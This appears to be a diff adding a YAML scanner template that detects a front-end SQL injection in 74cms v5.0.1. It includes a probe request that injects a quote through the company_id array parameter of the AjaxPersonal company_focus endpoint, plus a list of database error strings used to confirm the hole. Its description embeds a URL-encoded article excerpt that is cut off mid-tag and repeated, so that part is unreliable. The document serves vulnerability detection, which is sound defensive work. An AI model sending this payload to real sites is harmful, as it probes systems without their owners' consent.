@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-3642'
+Name: '74cms v5.0.1 前台sql注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/74cms/5.0.1/upload/index.php?m=&c=AjaxPersonal&a=company_focus&company_id[0]=match&company_id[1][0]=aaaaaaa%22'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】74cms v5.0.1 前台sql注入
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="acb1bf1ec89340c5ba8502e5cf69f512" id="AEFIR"%3E74cms v5.0.1 前台sql注入%3C/h1%3E%3Ch2 data-lake-id="3b359e75c6549021461c230850b1e85f" id="n6bkF"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="6ad61b3ee5e1e3dbed85dc8cb02412b4"%3E74cms 5.0.1 前台AjaxPersonalController.class.php存在SQL注入%3C/p%3E%3Ch2 data-lake-id="68270a8c5daf474fe4bc6b809fd2fd7e" id="EVkbg"%3E二、漏洞影响%3C/h2%3E%3Ch2 data-lake-id="1a2f9bd7f585f13687905777bb42afe6" id="dFf4C"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="19c663df53d244eb1e562f9a8f182658" id="MCwtF"%3E具体信息%3C/h3%3E%3Cp data-lake-id="181c2276f80609817d644aa9a9bfbd2d"%3E文件位置：74cms\upload\Application\Home\Controller\AjaxPersonalController.class.php%3C/p%3E%3Cp data-lake-id="2800bb9fca413d0b583f883bacce609f"%3E方法：function company_focus(\$company_id)%3C/p%3E%3Cp data-lake-id="25a44a46adbe21821165978bab2e8199"%3E是否需登录：需要%3C/p%3E%3Cp data-lake-id="c070db19d799b1afae032f2fa0e9ee0d"%3E登录权限：普通用户即可%3C/p%3E%3Cp data-lake-id="708a953bba48d843cc77fa8116467281"%3E%3Cbr /%3E%3C/p%3E%3Ch3 data-lake-id="5c7747a7191ca145a8f9fa1cb99
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-1392）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=101392
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 74cms v5.0.1 前台sql注入
+    Description: |
+      【语料描述】74cms v5.0.1 前台sql注入
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="acb1bf1ec89340c5ba8502e5cf69f512" id="AEFIR"%3E74cms v5.0.1 前台sql注入%3C/h1%3E%3Ch2 data-lake-id="3b359e75c6549021461c230850b1e85f" id="n6bkF"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="6ad61b3ee5e1e3dbed85dc8cb02412b4"%3E74cms 5.0.1 前台AjaxPersonalController.class.php存在SQL注入%3C/p%3E%3Ch2 data-lake-id="68270a8c5daf474fe4bc6b809fd2fd7e" id="EVkbg"%3E二、漏洞影响%3C/h2%3E%3Ch2 data-lake-id="1a2f9bd7f585f13687905777bb42afe6" id="dFf4C"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="19c663df53d244eb1e562f9a8f182658" id="MCwtF"%3E具体信息%3C/h3%3E%3Cp data-lake-id="181c2276f80609817d644aa9a9bfbd2d"%3E文件位置：74cms\upload\Application\Home\Controller\AjaxPersonalController.class.php%3C/p%3E%3Cp data-lake-id="2800bb9fca413d0b583f883bacce609f"%3E方法：function company_focus(\$company_id)%3C/p%3E%3Cp data-lake-id="25a44a46adbe21821165978bab2e8199"%3E是否需登录：需要%3C/p%3E%3Cp data-lake-id="c070db19d799b1afae032f2fa0e9ee0d"%3E登录权限：普通用户即可%3C/p%3E%3Cp data-lake-id="708a953bba48d843cc77fa8116467281"%3E%3Cbr /%3E%3C/p%3E%3Ch3 data-lake-id="5c7747a7191ca145a8f9fa1cb99
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-1392）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-1392)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-1392). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
